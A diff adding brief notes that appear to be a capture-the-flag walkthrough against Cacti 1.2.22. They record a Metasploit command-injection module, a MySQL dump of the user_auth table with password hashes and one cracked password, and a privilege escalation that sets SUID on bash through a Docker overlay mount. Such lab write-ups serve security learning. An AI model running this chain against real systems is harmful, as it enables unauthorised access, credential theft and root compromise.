@@ -1,0 +1,20 @@
+--> cacti 1.2.22
+msfconsole:
+msf> use linux/http/cacti_unauthenticated_cmd_injection
+Found exploitable local_data_id 6 for host_id 1
+
+#database_user = 'root';
+#database_password = 'root';
+
+$ mysql --host=db --user=root --password=root cacti -e "select username,password from user_auth"
+
+admin	$2y$10$IhEA.Og8vrvwueM7VEDkUes3pwc3zaBbQ/iuqMft/llx8utpR1hjC
+guest	43e9a4ab75570f5b
+marcus	$2y$10$vcrYth5YcCLlZaPDj6PwqOYTw68W1.3WeKlBn70JonsdW/MhFYK4C
+
+marcus:funkymonkey
+
+marcus$ findmnt
+--> /var/lib/docker/overlay2/c41d5854e43bd996e128d647cb526b73d04c9ad6325201c85f73fdba372cb2f1/merged
+$ chmod u+s ../bin/bash
+$ ../bin/bash -p
